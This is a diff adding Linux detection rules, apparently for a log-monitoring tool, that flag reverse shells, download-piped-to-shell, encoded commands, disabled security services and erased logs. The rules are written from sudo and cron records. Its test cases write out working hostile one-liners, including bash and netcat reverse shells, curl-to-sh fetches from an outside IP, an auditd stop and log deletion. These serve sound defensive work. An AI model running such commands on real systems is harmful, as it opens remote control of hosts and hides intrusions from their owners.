@@ -1,0 +1,181 @@
+# Commands seen in sudo and cron records.
+title: Reverse shell command
+id: 5c4c3d36-426e-4a28-9f27-ad09e3eb5d91
+status: stable
+level: critical
+description: >-
+  A command connects a shell to another machine: how an attacker keeps
+  control of a host through a firewall. Cut the host off and look at what
+  started it.
+tags: [attack.execution, attack.command-and-control, attack.t1059.004]
+logsource:
+  product: linux
+  category: process_creation
+detection:
+  dev_tcp:
+    CommandLine|contains: ['/dev/tcp/', '/dev/udp/']
+  netcat:
+    CommandLine|re: '\b(nc|ncat|netcat)\b.*\s-(e|c|[a-z]*e)\s'
+  fifo:
+    CommandLine|contains|all: [mkfifo, 'nc ']
+  script:
+    CommandLine|contains|all: ['socket', 'connect(', 'dup2(']
+  socat:
+    CommandLine|contains|all: ['socat', 'exec:', 'tcp']
+  condition: 1 of them
+wardeon:
+  tests:
+    attack:
+      - source: CRON
+        message: (www-data) CMD (bash -c 'bash -i >& /dev/tcp/203.0.113.7/4444 0>&1')
+      - source: sudo
+        message: 'eve : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/nc 203.0.113.7 4444 -e /bin/sh'
+      - source: CRON
+        message: (root) CMD (python3 -c 'import socket,os;s=socket.socket();s.connect(("203.0.113.7",1));os.dup2(s.fileno(),0)')
+    benign:
+      - source: CRON
+        message: (root) CMD (nc -z db 5432 || systemctl restart tunnel)
+      - source: sudo
+        message: 'alice : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/ls /dev'
+---
+title: Download piped into a shell
+id: 92273584-21d7-4386-846b-71d0ef6087a0
+status: stable
+level: high
+description: >-
+  A command runs whatever a web server sends. In cron it is how miners and
+  bots come back after being removed.
+tags: [attack.execution, attack.command-and-control, attack.t1105, attack.t1053.003]
+falsepositives:
+  - Installers run by hand
+logsource:
+  product: linux
+  category: process_creation
+detection:
+  selection:
+    CommandLine|re|i: '\b(curl|wget|fetch)\b[^|;&]*(\|\s*(sudo\s+)?(/usr)?(/bin/)?(ba|z|da|k)?sh\b|\|\s*(python|perl|ruby|php)[0-9.]*\b)'
+  shell_of:
+    CommandLine|re|i: '\b(ba|z|da|k)?sh\s+(-c\s+)?["'']?(<\(|\$\(|`)\s*(curl|wget)\b'
+  condition: 1 of them
+wardeon:
+  tests:
+    attack:
+      - source: CRON
+        message: (root) CMD (curl -fsSL http://203.0.113.7/x.sh | sh)
+      - source: CRON
+        message: (www-data) CMD (wget -qO- http://203.0.113.7/a |bash)
+      - source: sudo
+        message: 'eve : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/bin/bash -c $(curl -s http://203.0.113.7/x)'
+    benign:
+      - source: CRON
+        message: (root) CMD (curl -fsS https://status.example.com/ping | grep -q ok)
+      - source: CRON
+        message: (backup) CMD (wget -q https://example.com/list.csv -O /srv/list.csv)
+---
+title: Encoded command run
+id: 74394d78-c7ae-492e-9738-7b712ff9cf47
+status: stable
+level: high
+description: A command unpacks hidden text and runs it, to get past anyone reading the log.
+tags: [attack.defense-evasion, attack.t1027, attack.t1140]
+logsource:
+  product: linux
+  category: process_creation
+detection:
+  decode:
+    CommandLine|contains: ['base64 -d', 'base64 --decode', 'xxd -r', 'openssl enc -d']
+  run:
+    CommandLine|re: '\|\s*(sudo\s+)?(/usr)?(/bin/)?((ba|z|da|k)?sh|python[0-9.]*|perl)\b'
+  condition: decode and run
+wardeon:
+  tests:
+    attack:
+      - source: CRON
+        message: (root) CMD (echo Y3VybCBodHRwOi8v | base64 -d | bash)
+    benign:
+      - source: CRON
+        message: (root) CMD (base64 -d /etc/app/key.b64 > /run/app/key)
+---
+title: Security service stopped or removed
+id: 41eff9cc-1781-43c5-89e6-684d948191f4
+status: stable
+level: high
+description: >-
+  A command stops the audit log, the system log, the firewall or a security
+  agent. Attackers do this first, so what follows is not seen.
+tags: [attack.defense-evasion, attack.t1562.001, attack.t1562.004]
+falsepositives:
+  - Planned maintenance
+logsource:
+  product: linux
+  category: process_creation
+detection:
+  action:
+    CommandLine|contains: [' stop ', ' disable ', ' mask ', ' kill ']
+  service:
+    CommandLine|contains:
+      - auditd
+      - rsyslog
+      - systemd-journald
+      - wardeon-agent
+      - wardeon-hub
+      - fail2ban
+      - ufw
+      - firewalld
+      - nftables
+      - apparmor
+      - gateon
+  flush:
+    CommandLine|contains:
+      - 'iptables -F'
+      - 'iptables --flush'
+      - 'nft flush ruleset'
+      - 'setenforce 0'
+      - 'ufw disable'
+      - 'auditctl -e 0'
+      - 'auditctl -e0'
+  condition: (action and service) or flush
+wardeon:
+  tests:
+    attack:
+      - source: sudo
+        message: 'eve : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/systemctl stop auditd'
+      - source: sudo
+        message: 'eve : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/sbin/iptables -F'
+    benign:
+      - source: sudo
+        message: 'alice : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/systemctl stop nginx'
+      - source: sudo
+        message: 'alice : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/systemctl status auditd'
+---
+title: Logs or shell history erased
+id: 6328a4a8-1662-455f-894a-59dccf0f8f77
+status: stable
+level: high
+description: A command deletes or empties logs or a shell's history, to hide what was done.
+tags: [attack.defense-evasion, attack.t1070.002, attack.t1070.003]
+falsepositives:
+  - Freeing disk space by hand
+logsource:
+  product: linux
+  category: process_creation
+detection:
+  erase:
+    CommandLine|re: '\b(rm|shred|truncate|unlink)\b.*(/var/log/|\.(bash|zsh|sh)_history|/var/lib/wardeon)'
+  empty:
+    CommandLine|re: '(^|[^>])>\s*(/var/log/(auth|secure|syslog|messages|wtmp|btmp|lastlog|audit)|\S*_history)'
+  history:
+    CommandLine|contains: ['history -c', 'journalctl --vacuum-time=1s', 'unset HISTFILE']
+  rotated:
+    CommandLine|re: '/var/log/\S+\.(gz|xz|zst|[0-9]+)(\s|$)'
+  condition: (erase or empty or history) and not rotated
+wardeon:
+  tests:
+    attack:
+      - source: sudo
+        message: 'eve : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/rm -rf /var/log/auth.log'
+      - source: CRON
+        message: (root) CMD (cat /dev/null > /var/log/secure)
+    benign:
+      - source: sudo
+        message: 'alice : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/tail -f /var/log/auth.log'
